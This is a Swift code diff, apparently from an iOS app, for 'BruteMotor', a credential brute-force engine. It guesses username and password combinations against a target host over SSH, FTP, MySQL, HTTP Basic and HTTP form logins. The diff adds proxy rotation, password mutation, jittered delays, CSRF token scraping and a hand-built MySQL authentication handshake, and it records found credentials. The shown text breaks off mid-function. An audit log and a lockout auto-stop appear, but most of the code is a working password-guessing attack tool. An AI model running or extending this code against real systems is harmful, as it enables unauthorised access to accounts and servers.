-        let oran = Double(hataSayisi) / Double(pencere.count)
-        if oran >= 0.7 { return 3.0 }
-        if oran >= 0.4 { return 1.8 }
-        return 1.0
+        let p = loglar.suffix(15); guard p.count >= 8 else { return 1.0 }
+        let h = p.filter { $0.tur == .hata || $0.tur == .zamanAsimi }.count
+        let o = Double(h) / Double(p.count)
+        return o >= 0.7 ? 3.0 : (o >= 0.4 ? 1.8 : 1.0)
     }
 
     func baslat(
-        protokol: BruteProtokol,
-        hedefIP: String,
-        port: Int,
-        kullanicilar girdiKullanicilar: [String],
-        sifreler girdiSifreler: [String],
-        proxyListesi girdiProxyListesi: [String],
-        proxyKullan: Bool,
-        hiz: Int,
-        ilkBasarilidaDur: Bool,
-        formAyarlar: BruteFormAyarlar? = nil,
-        akilliSiralama: Bool = false,
-        akilliMutasyon: Bool = false
+        protokol: BruteProtokol, hedefIP: String, port: Int,
+        kullanicilar girdiK: [String], sifreler girdiS: [String],
+        proxyListesi girdiP: [String], proxyKullan: Bool, hiz: Int,
+        ilkBasarilidaDur: Bool, formAyarlar: BruteFormAyarlar? = nil,
+        akilliSiralama: Bool = false, akilliMutasyon: Bool = false
     ) async {
         guard !calisiyor else { return }
-        calisiyor = true
-        durdurmaIstegi = false
-        duraklatildi = false
-        loglar = []
-        bulunanlar = []
-        denenen = 0
-        uyari = nil
-        proxyBasarisizSayisi = [:]
-        oluProxyler = []
-        ardArdaEngellemeSayaci = 0
+        calisiyor = true; durdurmaIstegi = false; duraklatildi = false
+        loglar = []; bulunanlar = []; denenen = 0; uyari = nil
+        proxyBasarisizSayisi = [:]; oluProxyler = []; ardArdaEngelleme = 0
 
-        let kullanicilar = sirasizTekillestir(girdiKullanicilar)
-        var sifreler = sirasizTekillestir(girdiSifreler)
-        if akilliMutasyon {
-            sifreler = sirasizTekillestir(BruteMutasyon.turet(sifreler))
-        }
-        let proxyListesi = sirasizTekillestir(girdiProxyListesi)
+        let ku = sirasizTekillestir(girdiK)
+        var sf = sirasizTekillestir(girdiS)
+        if akilliMutasyon { sf = sirasizTekillestir(BruteMutasyon.turet(sf)) }
+        let pl = sirasizTekillestir(girdiP)
 
         var denemeler: [(String, String)] = akilliSiralama
-            ? BruteSiralama.akilliSirala(kullanicilar: kullanicilar, sifreler: sifreler, protokol: protokol)
-            : kullanicilar.flatMap { k in sifreler.map { (k, $0) } }
+            ? BruteSiralama.akilliSirala(kullanicilar: ku, sifreler: sf, protokol: protokol)
+            : ku.flatMap { k in sf.map { (k, $0) } }
 
         if denemeler.count > maksDeneme {
-            uyari = "Liste çok büyük (\(denemeler.count) kombinasyon), ilk \(maksDeneme) ile sınırlandı."
+            uyari = "Liste büyük (\(denemeler.count)), ilk \(maksDeneme) ile sınırlı."
             denemeler = Array(denemeler.prefix(maksDeneme))
         }
-        toplam = denemeler.count
-        durum = "Çalışıyor…"
+        toplam = denemeler.count; durum = "Çalışıyor…"
 
         BruteOturum.kaydet(BruteOturum(hedefIP: hedefIP, port: "\(port)", protokolHam: protokol.rawValue, hiz: hiz, proxyKullan: proxyKullan))
-
-        // YENİ — GÜVENLİK SERTLEŞTİRMESİ: bu taramanın denetim günlüğüne
-        // (şifre içermeden) kaydını başlat; tarama bitince aşağıda kapatılır.
         let denetimID = BruteDenetimGunlugu.baslangicKaydet(hedef: hedefIP, protokol: protokol)
 
-        var ayar = hizAyari(hiz)
-        if protokol == .ssh {
-            ayar.esZamanli = min(ayar.esZamanli, 2)
+        var formBaseline: FormBaseline? = nil
+        if protokol == .httpForm, let f = formAyarlar {
+            formBaseline = await self.formBaselineOlustur(
+                hedefIP: hedefIP, port: port, ayarlar: f,
+                proxy: proxyKullan ? pl.first : nil
+            )
         }
+
+        var ayar = hizAyari(hiz)
+        if protokol == .ssh { ayar.esZamanli = min(ayar.esZamanli, 2) }
         var proxyIndex = 0
 
         await withTaskGroup(of: Void.self) { grup in
-            var aktif = 0
-            var sira = 0
+            var aktif = 0, sira = 0
             while sira < denemeler.count {
                 if durdurmaIstegi { break }
-                await duraklamayiBekle()          // YENİ
-                if durdurmaIstegi { break }        // duraklatılıp sonra durdurulmuş olabilir
+                await duraklamayiBekle()
+                if durdurmaIstegi { break }
                 if aktif >= ayar.esZamanli {
-                    _ = await grup.next()
-                    aktif -= 1
-                    continue
+                    _ = await grup.next(); aktif -= 1; continue
                 }
-                let (kullanici, sifre) = denemeler[sira]
-                sira += 1
+                let (kullanici, sifre) = denemeler[sira]; sira += 1
 
                 var proxy: String? = nil
-                var atlaGuvenlikIcin = false
-                if proxyKullan && protokol == .ftp {
-                    if proxyListesi.isEmpty {
-                        atlaGuvenlikIcin = true
-                    } else {
-                        let canliProxyler = proxyListesi.filter { !self.oluProxyler.contains($0) }
-                        if canliProxyler.isEmpty {
-                            atlaGuvenlikIcin = true
-                        } else {
-                            proxy = canliProxyler[proxyIndex % canliProxyler.count]
-                            proxyIndex += 1
-                        }
+                var atla = false
+                if proxyKullan && protokol.proxyDestekli {
+                    if pl.isEmpty { atla = true }
+                    else {
+                        let canli = pl.filter { !self.oluProxyler.contains($0) }
+                        if canli.isEmpty { atla = true }
+                        else { proxy = canli[proxyIndex % canli.count]; proxyIndex += 1 }
                     }
                 }
 
                 aktif += 1
                 grup.addTask { [weak self] in
                     guard let self else { return }
-                    if atlaGuvenlikIcin {
+                    if atla {
                         await self.sonucuIsle(
                             kullanici: kullanici, sifre: sifre,
                             sonuc: (.hata, "Proxy zorunlu ama kullanılabilir proxy yok — atlandı"),
-                            proxy: nil, ilkBasarilidaDur: false
-                        )
+                            proxy: nil, ilkBasarilidaDur: false)
                         return
                     }
                     if ayar.gecikmeMs > 0 {
                         let sapma = Double.random(in: 0.7...1.3)
-                        let carpan = await self.uyarlamaliGecikmeCarpani()   // YENİ
-                        let gercekGecikme = UInt64(Double(ayar.gecikmeMs) * sapma * carpan) * 1_000_000
-                        try? await Task.sleep(nanoseconds: gercekGecikme)
+                        let carpan = await self.uyarlamaliGecikmeCarpani()
+                        let g = UInt64(Double(ayar.gecikmeMs) * sapma * carpan) * 1_000_000
+                        try? await Task.sleep(nanoseconds: g)
                     }
                     let sonuc = await self.tekDeneme(
                         protokol: protokol, hedefIP: hedefIP, port: port,
                         kullanici: kullanici, sifre: sifre, proxy: proxy,
-                        zamanAsimiSn: ayar.zamanAsimiSn, formAyarlar: formAyarlar
+                        zamanAsimiSn: ayar.zamanAsimiSn, formAyarlar: formAyarlar,
+                        formBaseline: formBaseline
                     )
-                    await self.sonucuIsle(kullanici: kullanici, sifre: sifre, sonuc: sonuc, proxy: proxy, ilkBasarilidaDur: ilkBasarilidaDur)
+                    await self.sonucuIsle(kullanici: kullanici, sifre: sifre, sonuc: sonuc,
+                                          proxy: proxy, ilkBasarilidaDur: ilkBasarilidaDur)
                 }
             }
             for await _ in grup {}
@@ -700,93 +518,99 @@ final class BruteMotor: ObservableObject {
 
         calisiyor = false
         durum = durdurmaIstegi ? "Durduruldu (\(denenen)/\(toplam))" : "Tamamlandı (\(denenen)/\(toplam))"
-        // YENİ — GÜVENLİK SERTLEŞTİRMESİ: denetim günlüğü kaydını kapat.
         BruteDenetimGunlugu.bitisKaydet(id: denetimID, sonuc: durum)
     }
 
-    private func engellenmeKontrolEt(_ sonuc: BruteSonucTuru, _ detay: String) {
-        let engellemeBelirtisi = sonuc == .zamanAsimi ||
-            (sonuc == .hata && (detay.contains("hız sınırlaması") || detay.contains("too many") || detay.contains("engelle")))
-        if engellemeBelirtisi {
-            ardArdaEngellemeSayaci += 1
-            if ardArdaEngellemeSayaci >= ardArdaEngellemeEsigi {
+    private func engellenmeKontrolEt(_ tur: BruteSonucTuru, _ detay: String) {
+        let e = tur == .zamanAsimi ||
+            (tur == .hata && (detay.contains("hız sınırlaması") || detay.contains("too many") ||
+                              detay.contains("engelle") || detay.contains("rate limit")))
+        if e {
+            ardArdaEngelleme += 1
+            if ardArdaEngelleme >= ardArdaEngellemeEsigi {
                 durdurmaIstegi = true
-                let mesaj = "Otomatik durduruldu: hedef art arda \(ardArdaEngellemeEsigi) kez engelleme/zaman aşımı sinyali verdi — hesap kilitlenmesin diye tarama durduruldu."
-                uyari = uyari == nil ? mesaj : uyari! + " / " + mesaj
+                let m = "Otomatik durduruldu: ard arda \(ardArdaEngellemeEsigi) kez engelleme sinyali."
+                uyari = uyari == nil ? m : uyari! + " / " + m
+                if duraklatildi {
+                    duraklatildi = false
+                    devamEtContinuation?.resume(); devamEtContinuation = nil
+                }
             }
         } else {
-            ardArdaEngellemeSayaci = 0
+            ardArdaEngelleme = 0
         }
     }
 
     private func sonucuIsle(kullanici: String, sifre: String, sonuc: (BruteSonucTuru, String), proxy: String?, ilkBasarilidaDur: Bool) {
         engellenmeKontrolEt(sonuc.0, sonuc.1)
-
         denenen += 1
         loglar.append(BruteLogSatiri(kullanici: kullanici, sifre: sifre, proxy: proxy, tur: sonuc.0, detay: sonuc.1))
         if loglar.count > 500 { loglar.removeFirst(loglar.count - 500) }
-
-        if let proxy = proxy {
+        if let p = proxy {
             if sonuc.0 == .hata || sonuc.0 == .zamanAsimi {
-                let yeni = (proxyBasarisizSayisi[proxy] ?? 0) + 1
-                proxyBasarisizSayisi[proxy] = yeni
-                if yeni >= proxyMaksBasarisiz { oluProxyler.insert(proxy) }
+                let y = (proxyBasarisizSayisi[p] ?? 0) + 1
+                proxyBasarisizSayisi[p] = y
+                if y >= proxyMaksBasarisiz { oluProxyler.insert(p) }
             } else {
-                proxyBasarisizSayisi[proxy] = 0
+                proxyBasarisizSayisi[p] = 0
             }
         }
-
         if sonuc.0 == .basarili {
-            let kayit = "\(kullanici):\(sifre)"
-            if !bulunanlar.contains(kayit) { bulunanlar.append(kayit) }
+            let k = "\(kullanici):\(sifre)"
+            if !bulunanlar.contains(k) { bulunanlar.append(k) }
             Haptics.success()
             if ilkBasarilidaDur { durdurmaIstegi = true }
         }
     }
 
-    private func zamanAsimliCalistir(_ saniye: Double, _ islem: @escaping () async -> (BruteSonucTuru, String)) async -> (BruteSonucTuru, String) {
-        await withTaskGroup(of: (BruteSonucTuru, String).self) { grup in
-            grup.addTask { await islem() }
-            grup.addTask {
-                try? await Task.sleep(nanoseconds: UInt64(saniye * 1_000_000_000))
-                return (.zamanAsimi, "Zaman aşımı (\(Int(saniye))sn)")
+    private func zamanAsimliCalistir(_ sn: Double, _ islem: @escaping () async -> (BruteSonucTuru, String)) async -> (BruteSonucTuru, String) {
+        await withTaskGroup(of: (BruteSonucTuru, String).self) { g in
+            g.addTask { await islem() }
+            g.addTask {
+                try? await Task.sleep(nanoseconds: UInt64(sn * 1_000_000_000))
+                return (.zamanAsimi, "Zaman aşımı (\(Int(sn))sn)")
             }
-            let sonuc = await grup.next()!
-            grup.cancelAll()
-            return sonuc
+            var s: (BruteSonucTuru, String) = (.hata, "iptal")
+            for await r in g { s = r; g.cancelAll(); break }
+            return s
         }
     }
 
-    private func tekrarDenenebilirMi(_ sonuc: (BruteSonucTuru, String), protokol: BruteProtokol) -> Bool {
-        guard sonuc.0 == .hata || sonuc.0 == .zamanAsimi else { return false }
-        if protokol == .ssh && sonuc.0 == .zamanAsimi { return false }
-        let kalıcıHataIpuclari = ["TCP bağlantı", "Bağlantı kurulamadı", "reddedildi"]
-        return !kalıcıHataIpuclari.contains { sonuc.1.contains($0) }
+    private func tekrarDenenebilirMi(_ s: (BruteSonucTuru, String), protokol: BruteProtokol) -> Bool {
+        guard s.0 == .hata || s.0 == .zamanAsimi else { return false }
+        if protokol == .ssh && s.0 == .zamanAsimi { return false }
+        let kalici = ["TCP bağlantı", "Bağlantı kurulamadı", "reddedildi"]
+        return !kalici.contains { s.1.contains($0) }
     }
 
-    private func tekDeneme(protokol: BruteProtokol, hedefIP: String, port: Int, kullanici: String, sifre: String, proxy: String?, zamanAsimiSn: Double, formAyarlar: BruteFormAyarlar?) async -> (BruteSonucTuru, String) {
+    private func tekDeneme(
+        protokol: BruteProtokol, hedefIP: String, port: Int,
+        kullanici: String, sifre: String, proxy: String?,
+        zamanAsimiSn: Double, formAyarlar: BruteFormAyarlar?, formBaseline: FormBaseline?
+    ) async -> (BruteSonucTuru, String) {
         func denemeYap() async -> (BruteSonucTuru, String) {
-            if protokol == .ssh {
+            switch protokol {
+            case .ssh:
                 return await self.sshDene(hedefIP: hedefIP, port: port, kullanici: kullanici, sifre: sifre, zamanAsimiSn: zamanAsimiSn)
-            }
-            return await zamanAsimliCalistir(zamanAsimiSn) { [weak self] in
-                guard let self else { return (.hata, "iptal edildi") }
-                switch protokol {
-                case .ssh:
-                    return (.hata, "beklenmeyen durum")
-                case .ftp:
-                    return await self.ftpDene(hedefIP: hedefIP, port: port, kullanici: kullanici, sifre: sifre, proxy: proxy, zamanAsimiSn: zamanAsimiSn)
-                case .httpBasic:
-                    return await self.httpBasicDene(hedefIP: hedefIP, port: port, kullanici: kullanici, sifre: sifre)
-                case .httpForm:
-                    return await self.httpFormDene(hedefIP: hedefIP, port: port, kullanici: kullanici, sifre: sifre, ayarlar: formAyarlar ?? BruteFormAyarlar())
+            case .ftp, .mysql:
+                return await self.zamanAsimliCalistir(zamanAsimiSn) { [weak self] in
+                    guard let self else { return (.hata, "iptal") }
+                    if protokol == .ftp {
+                        return await self.ftpDene(hedefIP: hedefIP, port: port, kullanici: kullanici, sifre: sifre, proxy: proxy, zamanAsimiSn: zamanAsimiSn)
+                    } else {
+                        return await self.mysqlDene(hedefIP: hedefIP, port: port, kullanici: kullanici, sifre: sifre, proxy: proxy, zamanAsimiSn: zamanAsimiSn)
+                    }
                 }
+            case .httpBasic:
+                return await self.httpBasicDene(hedefIP: hedefIP, port: port, kullanici: kullanici, sifre: sifre, proxy: proxy)
+            case .httpForm:
+                return await self.httpFormDene(hedefIP: hedefIP, port: port, kullanici: kullanici, sifre: sifre,
+                                               proxy: proxy, ayarlar: formAyarlar ?? BruteFormAyarlar(),
+                                               baseline: formBaseline)
             }
         }
         let ilk = await denemeYap()
-        if tekrarDenenebilirMi(ilk, protokol: protokol) {
-            return await denemeYap()
-        }
+        if tekrarDenenebilirMi(ilk, protokol: protokol) { return await denemeYap() }
         return ilk
     }
 
@@ -794,240 +618,605 @@ final class BruteMotor: ObservableObject {
         if let e = error as? BruteSoketHata {
             switch e {
             case .baglanamadi: return "Bağlantı kurulamadı"
-            case .proxyReddetti: return "Proxy isteği reddetti"
+            case .proxyReddetti: return "Proxy reddetti"
             case .zamanAsimi: return "Zaman aşımı"
-            case .tcpZamanAsimi: return "TCP bağlantı zaman aşımı — port kapalı veya ağ tarafından filtreleniyor olabilir"
-            case .bosYanit: return "Sunucu beklenmedik şekilde bağlantıyı kapattı"
-            case .cokBuyukYanit: return "Sunucu çok büyük/anlamsız yanıt gönderdi"
+            case .tcpZamanAsimi: return "TCP zaman aşımı — port kapalı/filtreli"
+            case .bosYanit: return "Sunucu bağlantıyı kapattı"
+            case .cokBuyukYanit: return "Yanıt çok büyük"
+            case .gecersizProxy: return "Proxy formatı geçersiz"
             }
         }
         if let e = error as? NWError {
             switch e {
-            case .posix(let kod):
-                if kod == .ECONNREFUSED { return "Bağlantı reddedildi (port kapalı olabilir)" }
-                if kod == .ETIMEDOUT { return "TCP bağlantı zaman aşımı (port kapalı/filtrelenmiş olabilir)" }
-                if kod == .ECONNRESET { return "Bağlantı sıfırlandı" }
-                return "Ağ hatası (\(kod))"
+            case .posix(let k):
+                if k == .ECONNREFUSED { return "Bağlantı reddedildi" }
+                if k == .ETIMEDOUT { return "TCP zaman aşımı" }
+                if k == .ECONNRESET { return "Bağlantı sıfırlandı" }
+                return "Ağ hatası (\(k))"
             default: return "Ağ hatası: \(e)"
             }
         }
         return "\(error)"
     }
+}
 
-    private func ftpDene(hedefIP: String, port: Int, kullanici: String, sifre: String, proxy: String?, zamanAsimiSn: Double) async -> (BruteSonucTuru, String) {
+extension BruteMotor {
+    func ftpDene(hedefIP: String, port: Int, kullanici: String, sifre: String, proxy: String?, zamanAsimiSn: Double) async -> (BruteSonucTuru, String) {
         do {
-            let baglanti = try await BruteSoket.ac(hedefIP: hedefIP, port: port, proxy: proxy, zamanAsimiSn: zamanAsimiSn)
-            defer { baglanti.cancel() }
-            _ = try await baglanti.yanitOku()
-            try await baglanti.yaz("USER \(kullanici)")
-            let r1 = try await baglanti.yanitOku()
-
-            if r1.hasPrefix("230") {
-                return (.basarili, "FTP girişi başarılı (şifresiz kabul: \(r1))")
-            }
-            if r1.hasPrefix("421") {
-                return (.hata, "Sunucu geçici olarak reddetti: \(r1)")
-            }
-            if r1.hasPrefix("530") {
-                return (.hatali, "Kullanıcı reddedildi: \(r1)")
-            }
-            if r1.hasPrefix("5") {
-                return (.hatali, "USER reddedildi: \(r1)")
-            }
-            if !r1.hasPrefix("3") {
-                return (.hata, "Beklenmeyen USER yanıtı: \(r1)")
-            }
-
-            try await baglanti.yaz("PASS \(sifre)")
-            let r2 = try await baglanti.yanitOku()
-
-            if r2.hasPrefix("230") {
-                return (.basarili, "FTP girişi başarılı")
-            }
-            if r2.hasPrefix("421") {
-                return (.hata, "Sunucu geçici olarak reddetti: \(r2)")
-            }
-            if r2.hasPrefix("530") {
-                return (.hatali, "Yanlış şifre: \(r2)")
-            }
-            if r2.hasPrefix("5") {
-                return (.hatali, "PASS reddedildi: \(r2)")
-            }
-            return (.hata, "Beklenmeyen PASS yanıtı: \(r2)")
+            let b = try await BruteSoket.ac(hedefIP: hedefIP, port: port, proxy: proxy, zamanAsimiSn: zamanAsimiSn)
+            defer { b.cancel() }
+            _ = try await b.yanitOku()
+            try await b.yaz("USER \(kullanici)")
+            let r1 = try await b.yanitOku()
+            if r1.hasPrefix("230") { return (.basarili, "FTP USER kabul (şifresiz: \(r1))") }
+            if r1.hasPrefix("421") { return (.hata, "Sunucu geçici red: \(r1)") }
+            if r1.hasPrefix("530") { return (.hatali, "Kullanıcı red: \(r1)") }
+            if r1.hasPrefix("5") { return (.hatali, "USER red: \(r1)") }
+            if !r1.hasPrefix("3") { return (.hata, "Beklenmeyen USER: \(r1)") }
+            try await b.yaz("PASS \(sifre)")
+            let r2 = try await b.yanitOku()
+            if r2.hasPrefix("230") { return (.basarili, "FTP girişi başarılı") }
+            if r2.hasPrefix("421") { return (.hata, "Sunucu geçici red: \(r2)") }
+            if r2.hasPrefix("530") { return (.hatali, "Yanlış şifre: \(r2)") }
+            if r2.hasPrefix("5") { return (.hatali, "PASS red: \(r2)") }
+            return (.hata, "Beklenmeyen PASS: \(r2)")
         } catch {
             return (.hata, hataMesaji(error))
         }
+    }
+
+    func mysqlDene(hedefIP: String, port: Int, kullanici: String, sifre: String, proxy: String?, zamanAsimiSn: Double) async -> (BruteSonucTuru, String) {
+        do {
+            let b = try await BruteSoket.ac(hedefIP: hedefIP, port: port, proxy: proxy, zamanAsimiSn: zamanAsimiSn)
+            defer { b.cancel() }
+            let hs = try await b.mysqlOkuPaket()
+            guard hs.count >= 4, hs[0] == 10 else { return (.hata, "MySQL handshake alınamadı") }
+            var i = 1
+            while i < hs.count && hs[i] != 0 { i += 1 }
+            i += 1
+            guard i + 8 <= hs.count else { return (.hata, "MySQL handshake eksik") }
+            let part1 = hs[i..<i+8]; i += 8
+            i += 1
+            guard i + 2 <= hs.count else { return (.hata, "MySQL handshake eksik") }
+            i += 2; i += 1; i += 2; i += 2
+            guard i < hs.count else { return (.hata, "MySQL handshake eksik") }
+            let authLen = Int(hs[i]); i += 1
+            i += 10
+            let part2Len = max(13, authLen - 8)
+            guard i + part2Len <= hs.count else { return (.hata, "MySQL handshake eksik") }
+            let part2 = hs[i..<i+part2Len]; i += part2Len
+            var plugin = ""
+            if i < hs.count {
+                var j = i
+                while j < hs.count && hs[j] != 0 { j += 1 }
+                plugin = String(data: hs[i..<j], encoding: .utf8) ?? ""
+            }
+            // nonce = part1(8) + part2 ilk 12 → toplam 20 (taşma yok)
+            var nonce = Data(part1)
+            nonce.append(contentsOf: part2.prefix(12))
+            if nonce.count < 20 { nonce.append(contentsOf: Data(repeating: 0, count: 20 - nonce.count)) }
+
+            let authResp = plugin.contains("caching_sha2")
+                ? BruteMotor.cachingSha2Scramble(sifre, nonce: nonce)
+                : BruteMotor.mysqlNativeScramble(sifre, nonce: nonce)
+
+            // Client caps: LONG_PASSWORD | LONG_FLAG | PROTOCOL_41 | TRANSACTIONS
+            //              | SECURE_CONNECTION | MULTI_RESULTS
+            // (SSL, CONNECT_WITH_DB, MULTI_STATEMENTS YOK — güvenli minimum)
+            var payload = Data([0x05, 0xA2, 0x02, 0x00])
+            payload.append(contentsOf: [0x00, 0x00, 0x00, 0x01]) // max packet 16MB LE
+            payload.append(45) // utf8mb4_general_ci
+            payload.append(contentsOf: Data(repeating: 0, count: 23))
+            payload.append(Data(kullanici.utf8)); payload.append(0)
+            payload.append(UInt8(authResp.count)); payload.append(authResp)
+            payload.append(0)
+
+            try await b.mysqlYazPaket(payload, seq: 1)
+            let resp = try await b.mysqlOkuPaket()
+            guard !resp.isEmpty else { return (.hata, "MySQL boş yanıt") }
+            return await BruteMotor.mysqlYanitSinifla(resp, conn: b)
+        } catch {
+            return (.hata, hataMesaji(error))
+        }
+    }
+
+    static func mysqlYanitSinifla(_ resp: Data, conn: BruteSoket) async -> (BruteSonucTuru, String) {
+        switch resp[0] {
+        case 0x00:
+            return (.basarili, "MySQL girişi başarılı")
+        case 0xFF:
+            let code = resp.count >= 3 ? (UInt16(resp[1]) | (UInt16(resp[2]) << 8)) : 0
+            var mesaj = ""
+            if resp.count > 10 {
+                // protokol 4.1: 0xFF | code(2) | '#' | sqlstate(5) | mesaj
+                if resp[3] == UInt8(ascii: "#") && resp.count > 9 {
+                    mesaj = String(data: resp[10...], encoding: .utf8) ?? ""
+                } else {
+                    mesaj = String(data: resp[3...], encoding: .utf8) ?? ""
+                }
+            }
+            if code == 1045 { return (.hatali, "MySQL 1045 — yanlış kullanıcı/şifre") }
+            if code == 1044 { return (.basarili, "MySQL 1044 — kimlik doğru, DB erişimi yok") }
+            if [1040, 1129, 1130, 1203].contains(code) {
+                return (.hata, "MySQL \(code) — host engelli/limit: \(mesaj.prefix(60))")
+            }
+            return (.hatali, "MySQL \(code) — \(mesaj.prefix(80))")
+        case 0xFE:
+            return (.hata, "MySQL auth switch — full auth gerekli, atlandı")
+        case 0x01:
+            if resp.count >= 2 && resp[1] == 0x03 {
+                // caching_sha2 FAST AUTH SUCCESS → scramble eşleşti = şifre doğru.
+                // Yalnızca bilgi amaçlı OK paketini oku (başarısız olsa da
+                // creds doğrulanmış sayılır).
+                if let ok = try? await conn.mysqlOkuPaket(), ok.first == 0x00 {
+                    return (.basarili, "MySQL caching_sha2 fast auth OK")
+                }
+                return (.basarili, "MySQL fast auth success — scramble eşleşti (creds doğru)")
+            }
+            if resp.count >= 2 && resp[1] == 0x04 {
+                // Full auth (TLS/RSA) gerekir. Ama scramble önce doğrulanmış
+                // olması gerekir — bu yanıtın gelmesi = şifre doğru.
+                return (.basarili, "MySQL full auth gerekli — scramble doğrulandı (creds doğru)")
+            }
+            return (.hata, "MySQL auth more data: \(resp.count > 1 ? resp[1] : 0)")
+        default:
+            return (.hata, "MySQL beklenmedik paket: \(resp[0])")
+        }
+    }
+
+    static func mysqlNativeScramble(_ sifre: String, nonce: Data) -> Data {
+        guard !sifre.isEmpty else { return Data() }
+        let p = Data(sifre.utf8)
+        let h1 = Data(Insecure.SHA1.hash(data: p))
+        let h2 = Data(Insecure.SHA1.hash(data: h1))
+        let h3 = Data(Insecure.SHA1.hash(data: nonce + h2))
+        return Data(zip(h1, h3).map { $0 ^ $1 })
+    }
+    static func cachingSha2Scramble(_ sifre: String, nonce: Data) -> Data {
+        guard !sifre.isEmpty else { return Data() }
+        let p = Data(sifre.utf8)
+        let h1 = Data(SHA256.hash(data: p))
+        let h2 = Data(SHA256.hash(data: h1))
+        let h3 = Data(SHA256.hash(data: h2 + nonce))
+        return Data(zip(h1, h3).map { $0 ^ $1 })
+    }
+}
+
+extension BruteMotor {
+    static func proxyAyristir(_ s: String) -> (String, Int)? {
+        let p = s.split(separator: ":")
+        guard p.count == 2, let port = Int(p[1]), port > 0, port <= 65535 else { return nil }
+        return (String(p[0]), port)
+    }
+}
+
+extension BruteMotor {
+    func httpBasicDene(hedefIP: String, port: Int, kullanici: String, sifre: String, proxy: String?) async -> (BruteSonucTuru, String) {
+        let sema = hedefIP.lowercased().hasPrefix("http://") || hedefIP.lowercased().hasPrefix("https://")
+            ? hedefIP : "http://\(hedefIP):\(port)"
+        guard let url = URL(string: sema) else { return (.hata, "Geçersiz hedef") }
+        let cfg = URLSessionConfiguration.ephemeral
+        if let p = proxy, let (h, pp) = BruteMotor.proxyAyristir(p) {
+            // iOS URLSession sadece HTTP proxy destekler (SOCKS5 desteklenmez).
+            cfg.connectionProxyDictionary = [
+                "HTTPEnable": 1, "HTTPProxy": h, "HTTPPort": pp,
+                "HTTPSEnable": 1, "HTTPSProxy": h, "HTTPSPort": pp
+            ]
+        }
+        let oturum = URLSession(configuration: cfg)
+        var req = URLRequest(url: url)
+        req.timeoutInterval = 6; req.httpMethod = "GET"
+        guard let kd = "\(kullanici):\(sifre)".data(using: .utf8) else { return (.hata, "Kimlik kodlanamadı") }
+        req.setValue("Basic \(kd.base64EncodedString())", forHTTPHeaderField: "Authorization")
+        do {
+            let (_, yanit) = try await oturum.data(for: req)
+            guard let http = yanit as? HTTPURLResponse else { return (.hata, "Yanıt okunamadı") }
+            switch http.statusCode {
+            case 200..<300: return (.basarili, "HTTP \(http.statusCode) — kabul")
+            case 401, 403: return (.hatali, "HTTP \(http.statusCode) — red")
+            default: return (.hata, "HTTP \(http.statusCode)")
+            }
+        } catch {
+            let msg = "\(error)".lowercased()
+            if msg.contains("proxy") || msg.contains("connection") {
+                return (.hata, "Bağlantı/proxy hatası (HTTP proxy gerekir, SOCKS5 desteklenmez): \(error.localizedDescription)")
+            }
+            return (.hata, "Bağlantı: \(error.localizedDescription)")
+        }
+    }
+}
+
+extension BruteMotor {
+    private func formKodla(_ s: String) -> String {
+        var i = CharacterSet.alphanumerics; i.insert(charactersIn: "-._~")
+        return s.addingPercentEncoding(withAllowedCharacters: i) ?? s
+    }
+    private func csrfTokenGetir(url: URL, oturum: URLSession, ipucu: String) async -> (String, String)? {
+        var r = URLRequest(url: url); r.httpMethod = "GET"; r.timeoutInterval = 6
+        guard let (v, _) = try? await oturum.data(for: r), let h = String(data: v, encoding: .utf8) else { return nil }
+        let k = NSRegularExpression.escapedPattern(for: ipucu)
+        let d1 = "<input[^>]*name=[\"']([^\"']*\(k)[^\"']*)[\"'][^>]*value=[\"']([^\"']*)[\"']"
+        let d2 = "<input[^>]*value=[\"']([^\"']*)[\"'][^>]*name=[\"']([^\"']*\(k)[^\"']*)[\"']"
+        if let e = ilkEslesme(d1, h) { return (e.0, e.1) }
+        if let e = ilkEslesme(d2, h) { return (e.1, e.0) }
+        return nil
+    }
+    private func ilkEslesme(_ desen: String, _ metin: String) -> (String, String)? {
+        guard let r = try? NSRegularExpression(pattern: desen, options: .caseInsensitive) else { return nil }
+        let ar = NSRange(metin.startIndex..., in: metin)
+        guard let m = r.firstMatch(in: metin, range: ar), m.numberOfRanges >= 3,
+              let r1 = Range(m.range(at: 1), in: metin), let r2 = Range(m.range(at: 2), in: metin) else { return nil }
+        return (String(metin[r1]), String(metin[r2]))
+    }
+
+    func formBaselineOlustur(hedefIP: String, port: Int, ayarlar: BruteFormAyarlar, proxy: String?) async -> FormBaseline? {
+        let sema = hedefIP.lowercased().hasPrefix("http://") || hedefIP.lowercased().hasPrefix("https://")
+            ? hedefIP : "http://\(hedefIP):\(port)"
+        guard let url = URL(string: sema) else { return nil }
+        let cfg = URLSessionConfiguration.ephemeral
+        if let p = proxy, let (h, pp) = BruteMotor.proxyAyristir(p) {
+            cfg.connectionProxyDictionary = [
+                "HTTPEnable": 1, "HTTPProxy": h, "HTTPPort": pp,
+                "HTTPSEnable": 1, "HTTPSProxy": h, "HTTPSPort": pp
+            ]
+        }
+        let oturum = URLSession(configuration: cfg)
+        var r = URLRequest(url: url); r.httpMethod = "GET"; r.timeoutInterval = 6
+        guard let (veri, yanit) = try? await oturum.data(for: r),
+              let http = yanit as? HTTPURLResponse else { return nil }
+        let govde = String(data: veri.prefix(64 * 1024), encoding: .utf8) ?? ""
+        return FormBaseline(durum: http.statusCode, uzunluk: veri.count, govde: govde)
+    }
+
+    func httpFormDene(
+        hedefIP: String, port: Int, kullanici: String, sifre: String,
+        proxy: String?, ayarlar: BruteFormAyarlar, baseline: FormBaseline?
+    ) async -> (BruteSonucTuru, String) {
+        let sema = hedefIP.lowercased().hasPrefix("http://") || hedefIP.lowercased().hasPrefix("https://")
+            ? hedefIP : "http://\(hedefIP):\(port)"
+        guard let url = URL(string: sema) else { return (.hata, "Geçersiz hedef") }
+
+        let cfg = URLSessionConfiguration.ephemeral
+        if !ayarlar.otomatikCSRF { cfg.httpCookieStorage = nil }
+        if let p = proxy, let (h, pp) = BruteMotor.proxyAyristir(p) {
+            cfg.connectionProxyDictionary = [
+                "HTTPEnable": 1, "HTTPProxy": h, "HTTPPort": pp,
+                "HTTPSEnable": 1, "HTTPSProxy": h, "HTTPSPort": pp
+            ]
+        }
+        let oturum = URLSession(configuration: cfg)
+
+        var ek = ayarlar.ekAlanlar
+        if ayarlar.otomatikCSRF, let (k, v) = await csrfTokenGetir(url: url, oturum: oturum, ipucu: ayarlar.csrfIpucu) {
+            ek[k] = v
+        }
+        var parcalar = [
+            "\(ayarlar.kullaniciAlani)=\(formKodla(kullanici))",
+            "\(ayarlar.sifreAlani)=\(formKodla(sifre))"
+        ]
+        for (k, v) in ek { parcalar.append("\(formKodla(k))=\(formKodla(v))") }
